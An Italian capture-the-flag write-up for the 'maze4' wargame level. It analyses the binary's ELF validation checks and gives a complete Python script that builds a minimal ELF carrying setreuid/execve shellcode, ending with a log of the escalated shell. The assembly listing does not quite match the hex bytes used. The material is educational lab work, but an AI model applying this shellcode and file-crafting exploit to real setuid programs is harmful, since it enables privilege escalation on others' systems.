@@ -1,0 +1,341 @@
+section .INTRODUZIONE
+
+;il binario maze4 e' un eseguibile ELF a 32 bit per architettura x86. Il programma riceve un percorso da linea di comando, apre il file indicato e ne verifica alcune caratteristiche strutturali prima di tentare di eseguirlo tramite execv(). L'obiettivo dell'analisi e' ricostruire i controlli effettuati dal programma e costruire un ELF minimale che li superi, contenendo al proprio interno uno shellcode capace di avviare una shell con l'identita' utente prevista dal livello successivo. L'analisi e' stata condotta attraverso il disassemblato con radare2 e le verifiche dinamiche con gdb. La generazione del payload e' stata successivamente automatizzata mediante uno script Python, utilizzando il modulo struct per costruire manualmente gli header ELF.
+
+section .ANALISI_DEL_BINARIO
+
+_Navigazione_del_flusso_di_esecuzione:
+
+open(argv[1], 0)
+stat(argv[1], &st)
+read(fd, &ehdr, ...)
+lseek(fd, ...)
+read(fd, &phdr, 0x20)
+
+;open() apre il file in sola lettura (O_RDONLY=0). stat() recupera le informazioni sul file, compresa la dimensione. read() acquisisce i dati dal file descriptor, mentre lseek() consente di spostarsi verso l'offset necessario per leggere il Program Header.
+
+_Verifica_dei_campi_ELF:
+
+mov     ecx, dword [ebp-0xa4]
+movzx   eax, byte [ebp-0x31]
+movzx   edx, al
+movzx   eax, byte [ebp-0x30]
+movzx   eax, al
+imul    eax, edx
+cmp     ecx, eax
+jne     fail
+
+;il primo operando viene letto come dword quindi 4 byte. I due valori successivi vengono invece letti come byte e azzerati nei rispettivi registri a 32 bit mediante movzx. imul moltiplica i due valori e cmp confronta il risultato con il dword precedentemente acquisito. Se i valori non coincidono, l'esecuzione prosegue verso il ramo di errore.
+
+;le verifiche dinamiche effettuate con gdb hanno permesso di osservare i valori effettivamente utilizzati, a fronte del contenuto del file ABCDEFGHILMNOPQRSTUVZWY:
+
+[ebp-0x31] = 0x48
+[ebp-0x30] = 0x49
+[ebp-0xa4] = 0x5251504f
+
+;I due byte 0x48 e 0x49 corrispondono rispettivamente ai caratteri ASCII 'H' e 'I'. Il DWORD 0x5251504f, interpretato in little-endian, corrisponde ai byte 4f 50 51 52, cioe' 'O', 'P', 'Q', 'R'.
+
+_Ricostruzione_della_struttura:
+
+;l'analisi delle variabili locali con radare2 (afv) ha permesso di associare l'indirizzo [ebp-0xa4] alla struttura Elf32_Phdr, precisamente al campo p_paddr.
+
+La struttura Elf32_Phdr e' composta da otto campi da 4 byte:
+
+Offset  Campo       Dimensione
++0x00   p_type      4 byte
++0x04   p_offset    4 byte
++0x08   p_vaddr     4 byte
++0x0c   p_paddr     4 byte
++0x10   p_filesz    4 byte
++0x14   p_memsz     4 byte
++0x18   p_flags     4 byte
++0x1c   p_align     4 byte
+
+
+;il campo p_paddr si trova quindi a offset +0x0c rispetto all'inizio del Program Header. La dimensione complessiva della struttura e' 32 byte.
+
+Il controllo richiede pertanto che:
+
+p_paddr = 0x48 * 0x49
+        = 72 * 73
+        = 5256
+        = 0x1488
+
+;il valore 0x1488 deve essere memorizzato in little-endian come 88 14 00 00.
+
+_Verifica_della_dimensione:
+
+cmp     eax, 0x7b
+
+;Il limite 0x7b corrisponde a 123 byte. Il file deve quindi rispettare il controllo sulla dimensione previsto dal programma, senza superare 123 byte.
+
+section .COSTRUZIONE_DELL_ELF
+
+_Individuazione_della_struttura_minimale:
+
+;per superare i controlli non e' necessario costruire un ELF completo di tutte le strutture normalmente presenti in un eseguibile. E' sufficiente predisporre un ELF32 valido per il loader Linux, contenente un ELF Header, un Program Header e il segmento eseguibile con il nostro shellcode.
+
+La struttura scelta e':
+
+Elemento             Dimensione    Offset
+ELF Header            52 byte       0x00
+Program Header        32 byte       0x34
+Shellcode             35 byte       0x54
+Padding NOP            4 byte       0x77
+Totale               123 byte       0x00-0x7A
+
+;le dimensioni di ELF Header e Program Header corrispondono rispettivamente a sizeof(Elf32_Ehdr)=52 e sizeof(Elf32_Phdr)=32. Lo shellcode inizia quindi all'offset 52+32=84, equivalente a 0x54.
+
+_Configurazione_dell_ELF_Header:
+
+;la struttura ELF32 Elf32_Ehdr e' composta da 52 byte. Il campo e_ident occupa i primi 16 byte, mentre i campi successivi contengono le informazioni generali del file.
+
+ident = (
+    b"\x7fELF" +
+    bytes([1, 1, 1, 0x48, 0x49]) +
+    b"\x00" * 7
+)
+
+;i primi quattro byte costituiscono la magic ELF: 0x7F 0x45 0x4C 0x46. Seguono EI_CLASS=1 (ELF32), EI_DATA=1 (little-endian), EI_VERSION=1 (versione corrente), EI_OSABI=0x48 e EI_ABIVERSION=0x49. I sette byte finali costituiscono il padding EI_PAD. I valori 0x48 e 0x49 sono stati scelti per soddisfare il controllo del programma. Nel contesto Linux x86 utilizzato, questi valori non impediscono il caricamento dell'eseguibile.
+
+;la struttura viene costruita con struct.pack():
+
+ehdr = struct.pack(
+    "<16sHHIIIIIHHHHHH",
+    ident,
+    2,
+    3,
+    1,
+    entry,
+    52,
+    0,
+    0,
+    52,
+    32,
+    1,
+    0, 0, 0
+)
+
+;il carattere '<' specifica l'ordinamento little-endian. Il formato 16s indica una sequenza di 16 byte, H un intero unsigned a 16 bit (2 byte) e I un intero unsigned a 32 bit (4 byte).
+
+;la corrispondenza tra i campi ELF e gli argomenti passati a struct.pack() e' la seguente:
+
+Offset  Campo        Valore   Significato
+0x00    e_ident      ident    Identificazione ELF
+0x10    e_type       2        ET_EXEC
+0x12    e_machine    3        EM_386
+0x14    e_version    1        EV_CURRENT
+0x18    e_entry      entry    Entry point
+0x1C    e_phoff      52       Offset Program Header
+0x20    e_shoff      0        Nessuna Section Header Table
+0x24    e_flags      0        Nessun flag specifico
+0x28    e_ehsize     52       Dimensione ELF Header
+0x2A    e_phentsize  32       Dimensione Program Header
+0x2C    e_phnum      1        Un Program Header
+0x2E    e_shentsize  0        Nessuna entry di sezione
+0x30    e_shnum      0        Nessuna sezione
+0x32    e_shstrndx   0        Nessuna string table di sezione
+
+;la dimensione complessiva e' 52 byte. La Section Header Table e' assente perche' non e' necessaria al caricamento e all'esecuzione del programma: il loader utilizza principalmente le informazioni contenute nei Program Header.
+
+_Configurazione_del_Program_Header:
+
+;il Program Header descrive il segmento che il loader deve mappare in memoria.
+
+BASE = 0x08048000
+SIZE = 123
+
+entry = BASE + 52 + 32
+
+phdr = struct.pack(
+    "<IIIIIIII",
+    1,
+    0,
+    BASE,
+    0x1488,
+    SIZE,
+    SIZE,
+    5,
+    0x1000
+)
+
+;BASE rappresenta l'indirizzo virtuale scelto per il caricamento del segmento. 0x08048000 e' un indirizzo convenzionale per eseguibili ELF32 x86 non-PIE, ma non e' un indirizzo obbligatorio imposto dal formato ELF. L'entry point viene calcolato sommando a BASE gli 84 byte occupati dagli header. Il risultato e' 0x08048054, indirizzo virtuale corrispondente all'inizio dello shellcode. Il valore 0x1000 indica un allineamento di 4096 byte, corrispondente alla dimensione di una pagina comunemente utilizzata. p_offset=0 e p_vaddr=0x08048000 sono congruenti modulo 0x1000, come richiesto dall'allineamento del segmento.
+
+;la corrispondenza degli argomenti con i campi Elf32_Phdr e':
+
+Campo      Valore       Significato
+p_type     1            PT_LOAD
+p_offset   0            Il segmento parte dall'offset 0 del file
+p_vaddr    0x08048000   Indirizzo virtuale di caricamento
+p_paddr    0x1488       Valore utilizzato dal controllo di maze4
+p_filesz   123          Dimensione del segmento nel file
+p_memsz    123          Dimensione del segmento in memoria
+p_flags   5             PF_R (4) + PF_X (1)
+p_align    0x1000       Allineamento a 4096 byte
+
+;il valore p_flags=5 abilita i permessi di lettura ed esecuzione, senza permesso di scrittura. p_paddr viene utilizzato da maze4 per la validazione, ma su Linux x86 non determina l'indirizzo virtuale del mapping: questo e' determinato da p_vaddr.
+
+section .SHELLCODE
+
+_Codice_eseguibile:
+
+;lo shellcode inserito nel segmento eseguibile e' il seguente:
+
+68 9d 3a 00 00
+5b
+53
+59
+6a 46
+58
+cd 80
+50
+68 2f 2f 73 68
+68 2f 62 69 6e
+89 e3
+50
+53
+89 e1
+99
+b0 0b
+cd 80
+
+global _start
+section .text
+
+_start:
+    
+    push   0x46
+    pop    eax
+    xor    ebx,ebx
+    mov bx, 0x3a9d   
+    xor    ecx,ecx
+    mov cx, 0x3a9d  
+    int    0x80
+ 
+    xor eax, eax
+
+    push eax
+    push 0x68732f2f
+    push 0x6e69622f
+    mov ebx, esp
+
+    ; argv = {"code", NULL}
+    push eax                ; argv[1] = NULL
+    push ebx                ; argv[0] = &"code"
+    mov ecx, esp            ; ecx = argv
+
+    ; envp = {NULL}
+    xor edx, edx
+    push edx
+    mov edx, esp            ; edx = envp
+
+    ; execve("code", argv, envp)
+    mov al, 0x0b
+    int 0x80
+
+    ; Se execve fallisce, termina il processo
+    mov ebx, eax
+    xor eax, eax
+    inc eax 
+    int 0x80
+
+;la prima parte prepara ed esegue la system call setreuid (0x46 = 70), impostando UID reale ed effettivo a 15005 (0x3a9d). Il valore viene caricato in ebx e ecx, mentre eax contiene il numero della system call. La seconda parte prepara la stringa "/bin//sh" sullo stack e costruisce l'array argv con un puntatore al percorso e un terminatore NULL. La system call successiva e' execve (0x0b = 11), che avvia la shell. Dopo setreuid(), in caso di successo eax contiene 0. Questo valore viene utilizzato per inserire il terminatore NULL nell'array argv; cdq azzera edx, utilizzato come terzo argomento di execve (envp=NULL). La dimensione complessiva dello shellcode e' 35 byte.
+
+
+section .GENERAZIONE_DEL_PAYLOAD
+
+_Costruzione_del_file:
+
+;il payload viene costruito concatenando ELF Header, Program Header e shellcode. Per raggiungere la dimensione richiesta di 123 byte vengono aggiunti quattro byte nop (0x90).
+
+import struct
+import os
+
+BASE = 0x08048000
+SIZE = 123
+
+ident = (
+    b"\x7fELF" +
+    bytes([1, 1, 1, 0x48, 0x49]) +
+    b"\x00" * 7
+)
+
+entry = BASE + 52 + 32
+
+ehdr = struct.pack(
+    "<16sHHIIIIIHHHHHH",
+    ident,
+    2,
+    3,
+    1,
+    entry,
+    52,
+    0,
+    0,
+    52,
+    32,
+    1,
+    0, 0, 0
+)
+
+phdr = struct.pack(
+    "<IIIIIIII",
+    1,
+    0,
+    BASE,
+    0x1488,
+    SIZE,
+    SIZE,
+    5,
+    0x1000
+)
+
+shellcode = bytes.fromhex(
+    "68 9d 3a 00 00 5b 53 59 6a 46 58 cd 80 "
+    "50 68 2f 2f 73 68 68 2f 62 69 6e "
+    "89 e3 50 53 89 e1 99 b0 0b cd 80"
+)
+
+payload = ehdr + phdr + shellcode
+payload += b"\x90" * (SIZE - len(payload))
+
+assert len(payload) == SIZE
+assert 0x48 * 0x49 == 0x1488
+
+with open("maze4_payload", "wb") as f:
+    f.write(payload)
+
+os.chmod("maze4_payload", 0o755)
+
+;struct.pack() serializza i campi delle strutture ELF secondo il formato specificato. bytes.fromhex() converte la rappresentazione esadecimale dello shellcode in una sequenza di byte. La concatenazione produce il payload completo. Il padding viene aggiunto con NOP (0x90), istruzione che non modifica lo stato della CPU, fino al raggiungimento dei 123 byte. Le assert verificano sia la dimensione finale sia la correttezza del prodotto utilizzato dal controllo di maze4. L'apertura del file in modalita' wb consente di scrivere i byte senza conversioni testuali. os.chmod() imposta i permessi 0755, rendendo il file eseguibile.
+
+section .VERIFICA_E_RISULTATO
+
+_Verifica_dei_controlli:
+
+;prima dell'esecuzione e' possibile verificare la struttura del file mediante readelf:
+
+readelf -h maze4_payload
+readelf -l maze4_payload
+
+;readelf -h mostra i campi dell'ELF Header, mentre readelf -l mostra i Program Header e i segmenti descritti. La presenza di un solo segmento PT_LOAD e' coerente con la struttura minimale costruita.
+
+_Esecuzione:
+
+maze4@maze:/tmp/bz$ /maze/maze4 /tmp/bz/maze4_payload
+valid file, executing
+$ whoami
+maze5
+
+;il programma supera i controlli strutturali e passa l'esecuzione al payload. La shell ottenuta permette di verificare l'identita' associata al livello successivo.
+
+section .CONCLUSIONI
+
+;l'analisi di maze4 ha permesso di approfondire il formato ELF32 e il funzionamento dei controlli effettuati da un programma prima di delegare l'esecuzione al loader Linux. La soluzione non richiede un ELF completo di sezioni, simboli o informazioni di linking: e' sufficiente un ELF minimale con un ELF Header valido, un Program Header PT_LOAD e un segmento contenente il codice eseguibile. L'aspetto piu' interessante e' l'utilizzo di campi normalmente destinati a informazioni descrittive per soddisfare i controlli specifici del programma:
+
+- EI_OSABI ed EI_ABIVERSION contengono i valori 0x48 e 0x49.
+- p_paddr contiene il prodotto 0x1488.
+- p_vaddr definisce invece l'indirizzo virtuale utilizzato per il caricamento.
+- e_entry punta direttamente all'inizio dello shellcode.
+
+;il caso evidenzia l'importanza di distinguere tra il modo in cui un programma interpreta una struttura binaria e il modo in cui la interpreta il loader del sistema operativo. La costruzione manuale del payload mediante Python ha inoltre permesso di comprendere concretamente la disposizione dei campi ELF, il loro ordinamento in memoria e il rapporto tra offset nel file e indirizzi virtuali.
